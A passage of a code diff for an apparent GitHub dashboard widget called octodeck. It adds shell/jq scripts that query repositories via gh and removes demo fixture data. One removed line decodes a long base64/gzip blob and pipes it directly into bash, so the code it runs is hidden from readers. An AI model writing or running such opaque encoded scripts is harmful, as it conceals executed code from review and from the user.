+      login: ($v.login // ""), name: ($v.name // ""), bio: ($v.bio // ""),
+      avatar: ($v.avatarUrl // ""), url: ($v.url // ("https://github.com/" + ($v.login // ""))),
+      status: (if $v.status == null then null else {emoji: ($v.status.emoji // ""), message: ($v.status.message // "")} end),
+      followers: ($v.followers.totalCount // 0), following: ($v.following.totalCount // 0),
+      reposCount: ($v.repositories.totalCount // 0),
+      updated: $updated, ts: $ts, stale: false,
+      errors: ([ $gqlErrors[]?.message ] + (if $notifOk == "1" or ($notifErr | length) == 0 then [] else [("notifications: " + $notifErr)] end)),
+      rateLimit: (if $d.rateLimit then {limit: $d.rateLimit.limit, remaining: $d.rateLimit.remaining, reset: (($d.rateLimit.resetAt // "") | epoch)} else null end),
+      reviewsCount: ($d.reviews.issueCount // 0), prsCount: ($d.prs.issueCount // 0), issuesCount: ($d.issues.issueCount // 0),
+      reviews: [ ($d.reviews.nodes // [])[]? | select(.number != null) | pr(.) ],
+      prs: [ ($d.prs.nodes // [])[]? | select(.number != null) | pr(.) ],
+      issues: [ ($d.issues.nodes // [])[]? | select(.number != null) | issue(.) ],
+      notifications: [
+        $n[0]? // [] | .[]? | select(.unread != false) |
+        (.subject.type // "") as $type |
+        (.repository.full_name // "") as $repo |
+        (.subject.url // "") as $su |
+        (if (($type == "Issue" or $type == "PullRequest" or $type == "Discussion") and ($su | startswith("https://api.github.com/repos/")))
+          then ($su | sub("^https://api.github.com/repos/"; "https://github.com/") | sub("/pulls/"; "/pull/"))
+         elif ($type == "Commit" and ($su | startswith("https://api.github.com/repos/")))
+          then ($su | sub("^https://api.github.com/repos/"; "https://github.com/") | sub("/commits/"; "/commit/"))
+         elif ($repo | length) > 0 then ("https://github.com/" + $repo)
+         else "https://github.com/notifications" end) as $web |
+        {
+          id: (.id | tostring), title: (.subject.title // "Notification"), type: $type,
+          reason: (.reason // ""), repo: $repo, unread: true,
+          updated: (.updated_at // ""), ts: ((.updated_at // "") | epoch), web: $web,
+          number: (try ($su | capture("/(?:issues|pulls)/(?<n>[0-9]+)$").n | tonumber) catch null)
+        }
+      ],
+      contributions: {
+        total: ($cal.totalContributions // 0),
+        currentStreak: cur_streak($flagsCur),
+        longestStreak: max_streak($flagsAll),
+        activeDays: ([$flagsAll[] | select(.)] | length),
+        weeks: [ $cal.weeks[]? | [ .contributionDays[]? | {d: .date, c: .contributionCount} ] ]
+      },
+      languages: (
+        [ $owned[] | select(.primaryLanguage != null) | {name: .primaryLanguage.name, color: (.primaryLanguage.color // "")} ]
+        | group_by(.name)
+        | map({name: .[0].name, color: .[0].color, count: length})
+        | sort_by(-.count) | .[:5]
+      ),
+      topRepos: (
+        [ $owned[] | {repo: .nameWithOwner, desc: (.description // ""), stars: (.stargazerCount // 0), lang: (.primaryLanguage.name // ""), url: (.url // ("https://github.com/" + .nameWithOwner))} ]
+        | sort_by(-.stars) | .[:4]
+      )
+    }
+' > "$tmp/out.json"
+
+if jq -e '.login != null and .login != ""' "$tmp/out.json" >/dev/null 2>&1; then
+  mkdir -p "$CACHE_DIR" 2>/dev/null && cp "$tmp/out.json" "$CACHE.tmp.$$" 2>/dev/null && mv "$CACHE.tmp.$$" "$CACHE" 2>/dev/null
+  cat "$tmp/out.json"
+else
+  err=$(jq -r '.errors[0].message // empty' "$tmp/gql.json" 2>/dev/null)
+  [ -z "$err" ] && err="GitHub request failed"
+  fallback "$err"
+fi
+""" + "\nOCTO_DASH\n") every 5m json timeout 40s
+  let watchScript = """
+set -u
+WATCH=${1:-}
+now_ts=$(date +%s)
+empty_ok() { printf '{"ok":true,"ts":%s,"repos":[],"errors":[]}\n' "$now_ts"; }
+if [ -z "$WATCH" ] || [ "$WATCH" = "null" ] || [ "$WATCH" = "[]" ]; then empty_ok; exit 0; fi
+if ! command -v gh >/dev/null 2>&1; then
+  printf '{"ok":false,"ts":%s,"repos":[],"errors":["github-cli (gh) is not installed"],"error":"github-cli (gh) is not installed"}\n' "$now_ts"; exit 0
+fi
+if ! gh auth status >/dev/null 2>&1; then
+  printf '{"ok":false,"auth":false,"ts":%s,"repos":[],"errors":[],"error":"Not signed in to GitHub"}\n' "$now_ts"; exit 0
+fi
+repos=$(printf '%s' "$WATCH" | jq -r '.[]? | strings' 2>/dev/null || true)
+q="query {"
+i=0
+old_ifs=$IFS
+IFS='
+'
+for r in $repos; do
+  case "$r" in
+    *[!A-Za-z0-9_./-]*|*/*/*|/*|*/|*".."*|*[!A-Za-z0-9_./-]*) continue ;;
+  esac
+  owner=${r%%/*}; name=${r#*/}
+  [ -n "$owner" ] && [ -n "$name" ] || continue
+  q="$q r$i: repository(owner: \"$owner\", name: \"$name\") { nameWithOwner description url stargazerCount forkCount isPrivate isArchived viewerHasStarred viewerSubscription pushedAt primaryLanguage { name color } defaultBranchRef { name target { ... on Commit { statusCheckRollup { state } } } } issues(states: OPEN) { totalCount } pullRequests(states: OPEN) { totalCount } latestRelease { tagName name publishedAt url } }"
+  i=$((i+1))
+  [ "$i" -ge 12 ] && break
+done
+IFS=$old_ifs
+q="$q }"
+if [ "$i" -eq 0 ]; then empty_ok; exit 0; fi
+tmp=$(mktemp -d 2>/dev/null) || { printf '{"ok":false,"ts":%s,"repos":[],"errors":["Could not create a temporary folder"],"error":"Could not create a temporary folder"}\n' "$now_ts"; exit 0; }
+trap 'rm -rf "$tmp"' EXIT
+gh api graphql -f query="$q" > "$tmp/gql.json" 2> "$tmp/gql.err"
+rc=$?
+if [ "$rc" -ne 0 ] && ! jq -e '.data != null' "$tmp/gql.json" >/dev/null 2>&1; then
+  err=$(jq -r '.errors[0].message // empty' "$tmp/gql.json" 2>/dev/null)
+  [ -z "$err" ] && err=$(head -c 300 "$tmp/gql.err" | tr '\n\r' '  ')
+  [ -z "$err" ] && err="GitHub request failed"
+  jq -n --arg e "$err" --argjson ts "$now_ts" '{ok:false, ts:$ts, repos:[], errors:[$e], error:$e}'
+  exit 0
+fi
+jq --argjson ts "$now_ts" '
+  def epoch: try fromdateiso8601 catch 0;
+  ([ .errors[]?.message ]) as $errs
+  | [ (.data // {}) | to_entries[] | select(.key | startswith("r")) | .value | select(. != null) |
+      { repo: (.nameWithOwner // ""), desc: (.description // ""), url: (.url // ""),
+        stars: (.stargazerCount // 0), forks: (.forkCount // 0),
+        private: (.isPrivate // false), archived: (.isArchived // false),
+        lang: (.primaryLanguage.name // ""), langColor: (.primaryLanguage.color // ""),
+        branch: (.defaultBranchRef.name // ""),
+        ci: ((.defaultBranchRef.target.statusCheckRollup.state // "") | ascii_downcase),
+        issues: (.issues.totalCount // 0), prs: (.pullRequests.totalCount // 0),
+        release: (if .latestRelease == null then null else {tag: (.latestRelease.tagName // ""), name: (.latestRelease.name // .latestRelease.tagName // ""), url: (.latestRelease.url // ""), at: (.latestRelease.publishedAt // "")} end),
+        starred: (.viewerHasStarred // false), sub: (.viewerSubscription // ""), pushedTs: ((.pushedAt // "") | epoch) }
+    ] as $repos
+  | { ok: true, ts: $ts, repos: $repos, errors: $errs, error: (if ($repos | length) == 0 and ($errs | length) > 0 then $errs[0] else "" end) }
+' "$tmp/gql.json"
+"""
+  source watchData = cmd("bash -c ${sh(watchScript)} octodeck ${sh(toJson(watch))}") every 3m json timeout 40s
+  let repoScript = """
+set -u
+R=${1:-}
+now_ts=$(date +%s)
+fail() { jq -n --arg e "$1" --arg r "$R" --argjson ts "$now_ts" '{ok:false, ts:$ts, repo:$r, error:$e, info:{}, issues:[], prs:[], releases:[], runs:[], counts:{issues:0,prs:0}}'; }
+if [ -z "$R" ] || [ "$R" = "null" ]; then fail "No repository selected"; exit 0; fi
+case "$R" in
+  *[!A-Za-z0-9_./-]*|*/*/*|/*|*/|*".."*) fail "Invalid repository name"; exit 0 ;;
+esac
+owner=${R%%/*}; name=${R#*/}
+if [ -z "$owner" ] || [ -z "$name" ]; then fail "Invalid repository name"; exit 0; fi
+if ! command -v gh >/dev/null 2>&1; then fail "github-cli (gh) is not installed"; exit 0; fi
+if ! gh auth status >/dev/null 2>&1; then fail "Not signed in to GitHub"; exit 0; fi
+tmp=$(mktemp -d 2>/dev/null) || { fail "Could not create a temporary folder"; exit 0; }
+trap 'rm -rf "$tmp"' EXIT
+GQL='query($owner: String!, $name: String!) {
+  repository(owner: $owner, name: $name) {
+    nameWithOwner description url stargazerCount forkCount isPrivate isArchived viewerHasStarred viewerSubscription
+    primaryLanguage { name color }
+    defaultBranchRef { name target { ... on Commit { statusCheckRollup { state } } } }
+    issues(states: OPEN, first: 12, orderBy: {field: UPDATED_AT, direction: DESC}) {
+      totalCount
+      nodes { number title url updatedAt author { login avatarUrl } labels(first: 5) { nodes { name color } } comments { totalCount } }
+    }
+    pullRequests(states: OPEN, first: 12, orderBy: {field: UPDATED_AT, direction: DESC}) {
+      totalCount
+      nodes { number title url updatedAt isDraft mergeable reviewDecision additions deletions changedFiles author { login avatarUrl } headRefName baseRefName }
+    }
+    releases(first: 8, orderBy: {field: CREATED_AT, direction: DESC}) {
+      nodes { tagName name publishedAt url isPrerelease }
+    }
+  }
+}'
+gh api graphql -f query="$GQL" -f owner="$owner" -f name="$name" > "$tmp/gql.json" 2> "$tmp/gql.err"
+rc=$?
+if [ "$rc" -ne 0 ] || ! jq -e '.data.repository != null' "$tmp/gql.json" >/dev/null 2>&1; then
+  err=$(jq -r '.errors[0].message // empty' "$tmp/gql.json" 2>/dev/null)
+  [ -z "$err" ] && err=$(head -c 400 "$tmp/gql.err" | tr '\n\r' '  ')
+  [ -z "$err" ] && err="Repository not found or not accessible"
+  fail "$err"
+  exit 0
+fi
+gh run list --repo "$R" --limit 8 --json databaseId,workflowName,displayTitle,status,conclusion,createdAt,url,headBranch > "$tmp/runs.json" 2>/dev/null || echo '[]' > "$tmp/runs.json"
+jq --argjson ts "$now_ts" --arg repo "$R" --slurpfile runs "$tmp/runs.json" '
+  def epoch: try fromdateiso8601 catch 0;
+  .data.repository as $r
+  | {
+      ok: true, ts: $ts, repo: $repo, error: "",
+      info: {
+        name: $r.nameWithOwner,
+        desc: ($r.description // ""),
+        url: ($r.url // ("https://github.com/" + $r.nameWithOwner)),
+        stars: ($r.stargazerCount // 0), forks: ($r.forkCount // 0),
+        private: ($r.isPrivate // false), archived: ($r.isArchived // false),
+        lang: ($r.primaryLanguage.name // ""), langColor: ($r.primaryLanguage.color // ""),
+        branch: ($r.defaultBranchRef.name // ""),
+        ci: (($r.defaultBranchRef.target.statusCheckRollup.state // "") | ascii_downcase),
+        starred: ($r.viewerHasStarred // false), sub: ($r.viewerSubscription // "")
+      },
+      issues: [ ($r.issues.nodes // [])[]? | select(.number != null) | {
+        number, title, url, updated: (.updatedAt // ""), ts: ((.updatedAt // "") | epoch),
+        author: (.author.login // "ghost"), avatar: (.author.avatarUrl // ""),
+        labels: [ (.labels.nodes // [])[]? | {name: (.name // ""), color: (.color // "")} ],
+        comments: (.comments.totalCount // 0)
+      } ],
+      prs: [ ($r.pullRequests.nodes // [])[]? | select(.number != null) | {
+        number, title, url, updated: (.updatedAt // ""), ts: ((.updatedAt // "") | epoch),
+        draft: (.isDraft // false), mergeable: (.mergeable // ""), decision: (.reviewDecision // ""),
+        additions: (.additions // 0), deletions: (.deletions // 0), files: (.changedFiles // 0),
+        author: (.author.login // "ghost"), head: (.headRefName // ""), base: (.baseRefName // "")
+      } ],
+      releases: [ ($r.releases.nodes // [])[]? | select(.tagName != null) | {
+        tag: .tagName, name: (.name // .tagName), url: (.url // ""),
+        at: (.publishedAt // ""), ts: ((.publishedAt // "") | epoch), pre: (.isPrerelease // false)
+      } ],
+      runs: [ $runs[0]? // [] | .[]? | {
+        id: (.databaseId // 0), workflow: (.workflowName // ""), title: (.displayTitle // ""),
+        status: (.status // ""), conclusion: (.conclusion // ""), branch: (.headBranch // ""),
+        url: (.url // ""), at: (.createdAt // ""), ts: ((.createdAt // "") | epoch)
+      } ],
+      counts: { issues: ($r.issues.totalCount // 0), prs: ($r.pullRequests.totalCount // 0) }
+    }
+' "$tmp/gql.json"
+"""
+  source repoData = cmd("bash -c ${sh(repoScript)} octodeck ${sh(selRepo)}") every 2m json timeout 40s
   source repoSearch = http(searchQ == "" ? null : "https://api.github.com/search/repositories?q=${enc(searchQ)}&sort=stars&order=desc&per_page=12", {Accept: "application/vnd.github+json"}) every 5m json timeout 20s status
-  source detailData = cmd("export OCTO_KIND=${sh(detailKind)} OCTO_REPO=${sh(detailRepo)} OCTO_NUM=${sh(detailNum)}; echo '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' | base64 -d | gzip -d | bash -s --") every 2m json timeout 40s
-
-  // ---------- demo fixture (only used by screens.txt previews) ----------
-  let DEMO_NOW = 1798536000
-  let demoWeeks = range(53).map(w => range(7).map(d => { d: "", c: (w * 13 + d * 7 + w * d) % 5 }))
-  let demoDash = {
-    ok: true, auth: true, login: "Djoystick", name: "Dmitry", bio: "Building small tools for a big desktop.",
-    avatar: "", url: "https://github.com/Djoystick", status: { emoji: "🛠️", message: "Shipping octodeck" },
-    followers: 128, following: 42, reposCount: 16, updated: "2026-12-29T07:40:00Z", ts: DEMO_NOW, stale: false,
-    errors: [], rateLimit: { limit: 5000, remaining: 4872, reset: DEMO_NOW + 1800 },
-    reviewsCount: 2, prsCount: 2, issuesCount: 2,
-    reviews: [
-      { repo: "octodeck/lab", number: 14, title: "Add heatmap month labels", url: "https://github.com/octodeck/lab/pull/14", author: "djoystick", avatar: "", updated: "2026-12-29T07:25:00Z", ts: DEMO_NOW - 900, draft: false, decision: "REVIEW_REQUIRED", mergeable: "MERGEABLE", additions: 148, deletions: 22, files: 6 },
-      { repo: "cli/cli", number: 1310, title: "Improve auth token refresh hints", url: "https://github.com/cli/cli/pull/1310", author: "ghost", avatar: "", updated: "2026-12-29T05:30:00Z", ts: DEMO_NOW - 7200, draft: false, decision: "REVIEW_REQUIRED", mergeable: "MERGEABLE", additions: 64, deletions: 11, files: 3 }
-    ],
-    prs: [
-      { repo: "Djoystick/openrouter-free-agents", number: 22, title: "Add monthly release cadence", url: "https://github.com/Djoystick/openrouter-free-agents/pull/22", author: "Djoystick", avatar: "", updated: "2026-12-28T19:10:00Z", ts: DEMO_NOW - 43200, draft: false, decision: "", mergeable: "MERGEABLE", additions: 210, deletions: 30, files: 5 },
-      { repo: "octodeck/lab", number: 11, title: "Persist the last tab across launches", url: "https://github.com/octodeck/lab/pull/11", author: "Djoystick", avatar: "", updated: "2026-12-27T14:00:00Z", ts: DEMO_NOW - 129600, draft: false, decision: "APPROVED", mergeable: "MERGEABLE", additions: 42, deletions: 8, files: 2 }
-    ],
-    issues: [
-      { repo: "octodeck/lab", number: 12, title: "Pin repositories from the deck", url: "https://github.com/octodeck/lab/issues/12", author: "djoystick", updated: "2026-12-28T22:00:00Z", ts: DEMO_NOW - 36000, labels: [{ name: "enhancement", color: "a2eeef" }, { name: "good first issue", color: "7057ff" }], comments: 3 },
-      { repo: "cli/cli", number: 1302, title: "Document notifications scope for fine-grained tokens", url: "https://github.com/cli/cli/issues/1302", author: "ghost", updated: "2026-12-27T10:00:00Z", ts: DEMO_NOW - 79200, labels: [{ name: "docs", color: "0075ca" }], comments: 5 }
-    ],
-    notifications: [
-      { id: "16123456789", title: "Add heatmap month labels", type: "PullRequest", reason: "review_requested", repo: "octodeck/lab", unread: true, updated: "2026-12-29T07:25:00Z", ts: DEMO_NOW - 900, web: "https://github.com/octodeck/lab/pull/14", number: 14 },
-      { id: "16123456790", title: "Pin repositories from the deck", type: "Issue", reason: "mention", repo: "octodeck/lab", unread: true, updated: "2026-12-29T06:10:00Z", ts: DEMO_NOW - 5400, web: "https://github.com/octodeck/lab/issues/12", number: 12 },
-      { id: "16123456791", title: "Add monthly release cadence", type: "PullRequest", reason: "author", repo: "Djoystick/openrouter-free-agents", unread: true, updated: "2026-12-28T19:10:00Z", ts: DEMO_NOW - 86400, web: "https://github.com/Djoystick/openrouter-free-agents/pull/22", number: 22 },
-      { id: "16123456792", title: "Improve auth token refresh hints", type: "PullRequest", reason: "comment", repo: "cli/cli", unread: true, updated: "2026-12-27T20:00:00Z", ts: DEMO_NOW - 172800, web: "https://github.com/cli/cli/pull/1310", number: 1310 }
-    ],
-    contributions: { total: 1362, currentStreak: 3, longestStreak: 19, activeDays: 116, weeks: demoWeeks },
-    languages: [{ name: "TypeScript", color: "#3178c6", count: 7 }, { name: "JavaScript", color: "#f1e05a", count: 4 }, { name: "Python", color: "#3572A5", count: 3 }, { name: "Kotlin", color: "#A97BFF", count: 1 }],
-    topRepos: [{ repo: "Djoystick/openrouter-free-agents", desc: "Pick free OpenRouter models for agents", stars: 14, lang: "Python", url: "https://github.com/Djoystick/openrouter-free-agents" }, { repo: "Djoystick/omarchy-dotfiles", desc: "Personal Omarchy tweaks", stars: 9, lang: "Shell", url: "https://github.com/Djoystick/omarchy-dotfiles" }, { repo: "Djoystick/octodeck", desc: "GitHub command deck for the launcher", stars: 7, lang: "TypeScript", url: "https://github.com/Djoystick/octodeck" }]
-  }
-  let demoWatch = {
-    ok: true, ts: DEMO_NOW, errors: [], error: "",
-    repos: [
-      { repo: "cli/cli", desc: "GitHub's official command line tool", url: "https://github.com/cli/cli", stars: 42100, forks: 7600, private: false, archived: false, lang: "Go", langColor: "#00ADD8", branch: "trunk", ci: "success", issues: 1114, prs: 78, release: { tag: "v2.83.0", name: "v2.83.0", url: "https://github.com/cli/cli/releases/tag/v2.83.0", at: "2026-12-20T18:00:00Z" }, starred: true, sub: "SUBSCRIBED", pushedTs: DEMO_NOW - 9600 },
-      { repo: "octodeck/lab", desc: "GitHub command deck for the launcher", url: "https://github.com/octodeck/lab", stars: 7, forks: 1, private: true, archived: false, lang: "TypeScript", langColor: "#3178c6", branch: "main", ci: "success", issues: 3, prs: 2, release: { tag: "v0.1.0", name: "octodeck 0.1.0", url: "https://github.com/octodeck/lab/releases/tag/v0.1.0", at: "2026-12-18T12:00:00Z" }, starred: true, sub: "SUBSCRIBED", pushedTs: DEMO_NOW - 7200 },
-      { repo: "Djoystick/openrouter-free-agents", desc: "Pick free OpenRouter models for agents", url: "https://github.com/Djoystick/openrouter-free-agents", stars: 14, forks: 2, private: false, archived: false, lang: "Python", langColor: "#3572A5", branch: "main", ci: "failure", issues: 2, prs: 0, release: null, starred: true, sub: "UNSUBSCRIBED", pushedTs: DEMO_NOW - 148800 }
-    ]
-  }
-  let demoRepo = {
-    ok: true, ts: DEMO_NOW, repo: "octodeck/lab", error: "",
-    info: { name: "octodeck/lab", desc: "GitHub command deck for the launcher", url: "https://github.com/octodeck/lab", stars: 7, forks: 1, private: true, archived: false, lang: "TypeScript", langColor: "#3178c6", branch: "main", ci: "success", starred: true, sub: "SUBSCRIBED" },
-    issues: [
-      { number: 12, title: "Pin repositories from the deck", url: "https://github.com/octodeck/lab/issues/12", updated: "2026-12-28T22:00:00Z", ts: DEMO_NOW - 36000, author: "djoystick", avatar: "", labels: [{ name: "enhancement", color: "a2eeef" }, { name: "good first issue", color: "7057ff" }], comments: 3 },
-      { number: 9, title: "Month labels above the contribution heatmap", url: "https://github.com/octodeck/lab/issues/9", updated: "2026-12-27T09:00:00Z", ts: DEMO_NOW - 90000, author: "djoystick", avatar: "", labels: [{ name: "design", color: "fbca04" }], comments: 1 },
-      { number: 7, title: "Cache watchlist snapshots for offline launches", url: "https://github.com/octodeck/lab/issues/7", updated: "2026-12-24T16:00:00Z", ts: DEMO_NOW - 324000, author: "ghost", avatar: "", labels: [{ name: "enhancement", color: "a2eeef" }], comments: 4 }
-    ],
-    prs: [
-      { number: 14, title: "Add heatmap month labels", url: "https://github.com/octodeck/lab/pull/14", updated: "2026-12-29T07:25:00Z", ts: DEMO_NOW - 900, draft: false, mergeable: "MERGEABLE", decision: "REVIEW_REQUIRED", additions: 148, deletions: 22, files: 6, author: "djoystick", head: "heatmap-labels", base: "main" },
-      { number: 11, title: "Persist the last tab across launches", url: "https://github.com/octodeck/lab/pull/11", updated: "2026-12-27T14:00:00Z", ts: DEMO_NOW - 129600, draft: true, mergeable: "UNKNOWN", decision: "", additions: 42, deletions: 8, files: 2, author: "djoystick", head: "persist-tab", base: "main" }
-    ],
-    releases: [
-      { tag: "v0.1.0", name: "octodeck 0.1.0", url: "https://github.com/octodeck/lab/releases/tag/v0.1.0", at: "2026-12-18T12:00:00Z", ts: DEMO_NOW - 920000, pre: false }
-    ],
-    runs: [
-      { id: 9001, workflow: "CI", title: "Add heatmap month labels", status: "completed", conclusion: "success", branch: "heatmap-labels", url: "https://github.com/octodeck/lab/actions/runs/9001", at: "2026-12-29T07:20:00Z", ts: DEMO_NOW - 1200 },
-      { id: 8994, workflow: "CI", title: "Persist the last tab across launches", status: "completed", conclusion: "failure", branch: "persist-tab", url: "https://github.com/octodeck/lab/actions/runs/8994", at: "2026-12-27T13:50:00Z", ts: DEMO_NOW - 138000 },
-      { id: 8988, workflow: "Release", title: "v0.1.0", status: "completed", conclusion: "success", branch: "main", url: "https://github.com/octodeck/lab/actions/runs/8988", at: "2026-12-18T12:00:00Z", ts: DEMO_NOW - 920000 }
-    ],
-    counts: { issues: 3, prs: 2 }
-  }
-
-  let demoDetail = {
-    ok: true, ts: DEMO_NOW, repo: "octodeck/lab", kind: "pr", number: 14, error: "",
-    item: {
-      title: "Add heatmap month labels", state: "open", draft: false, merged: false,
-      body: "Adds month labels above the contribution heatmap and keeps the grid readable on narrow tiles. Closes #9.",
-      author: "djoystick", avatar: "", url: "https://github.com/octodeck/lab/pull/14",
-      updated: "2026-12-29T07:25:00Z", additions: 148, deletions: 22, files: 6,
-      head: "heatmap-labels", base: "main", comments: 2,
-      labels: [{ name: "enhancement", color: "a2eeef" }, { name: "ui", color: "fbca04" }]
-    },
-    comments: [
-      { author: "djoystick", body: "Ready for another pass — labels now follow the theme palette.", at: "2026-12-29T07:10:00Z", ts: DEMO_NOW - 1800 },
-      { author: "octocat", body: "Looks clean. One nit: keep the month text at 6px on AMBER.", at: "2026-12-29T07:22:00Z", ts: DEMO_NOW - 600 }
-    ],
-    files: [
-      { path: "src/ui/Heatmap.tsx", status: "modified", additions: 92, deletions: 14, changes: 106,
-        patch: "@@ -18,6 +18,9 @@\n-  const labelSize = 7;\n+  const labelSize = 6;\n+  const months = monthLabels(weeks);\n   return <Grid weeks={weeks} />;" },
-      { path: "src/ui/MonthLabels.tsx", status: "added", additions: 18, deletions: 0, changes: 18,
-        patch: "@@ -0,0 +1,3 @@\n+export function MonthLabels() {\n+  return null;\n+}" },
-      { path: "src/ui/Heatmap.module.css", status: "modified", additions: 24, deletions: 6, changes: 30,
-        patch: "@@ -4,3 +4,5 @@\n .heatmap { gap: 2px; }\n+.month-label { font-size: 6px; }\n-.month-label { font-size: 9px; }" },
-      { path: "tests/heatmap.test.ts", status: "modified", additions: 14, deletions: 2, changes: 16,
-        patch: "@@ -42,2 +42,3 @@\n+  expect(labels).toHaveLength(12);\n-  expect(labels).toHaveLength(11);" },
-      { path: "docs/preview.png", status: "added", additions: 0, deletions: 0, changes: 0, patch: "" }
-    ],
-    commits: [
-      { sha: "9f3a2c1", message: "Add month labels above the heatmap grid", author: "djoystick", at: "2026-12-29T06:00:00Z", ts: DEMO_NOW - 3600, url: "https://github.com/octodeck/lab/commit/9f3a2c1" },
-      { sha: "4be7210", message: "Tune spacing for narrow tiles", author: "djoystick", at: "2026-12-29T05:20:00Z", ts: DEMO_NOW - 6000, url: "https://github.com/octodeck/lab/commit/4be7210" },
-      { sha: "c81d05e", message: "Keep month text at 6px on AMBER", author: "octocat", at: "2026-12-29T06:56:00Z", ts: DEMO_NOW - 1200, url: "https://github.com/octodeck/lab/commit/c81d05e" }
-    ],
-    checks: [
-      { name: "lint", status: "completed", conclusion: "success", app: "github-actions", url: "https://github.com/octodeck/lab/actions/runs/1", ts: DEMO_NOW - 1500 },
-      { name: "test (unit)", status: "completed", conclusion: "failure", app: "github-actions", url: "https://github.com/octodeck/lab/actions/runs/2", ts: DEMO_NOW - 1400 },
-      { name: "build (linux)", status: "completed", conclusion: "success", app: "github-actions", url: "https://github.com/octodeck/lab/actions/runs/3", ts: DEMO_NOW - 1300 },
-      { name: "preview", status: "in_progress", conclusion: "", app: "vercel", url: "https://github.com/octodeck/lab/actions/runs/4", ts: DEMO_NOW - 500 }
-    ],
-    threads: [
-      { id: "PRRT_demo_thread_1", resolved: false, outdated: false, path: "src/ui/Heatmap.tsx", line: 42,
-        comments: [
-          { author: "octocat", body: "Keep the month label at 6px on AMBER; wider glyphs collide in the narrow tile.", at: "2026-12-29T07:05:00Z", ts: DEMO_NOW - 2400, url: "https://github.com/octodeck/lab/pull/14#discussion_r1" },
-          { author: "djoystick", body: "Fixed in c81d05e — spacing now follows the palette.", at: "2026-12-29T07:14:00Z", ts: DEMO_NOW - 1800, url: "https://github.com/octodeck/lab/pull/14#discussion_r2" }
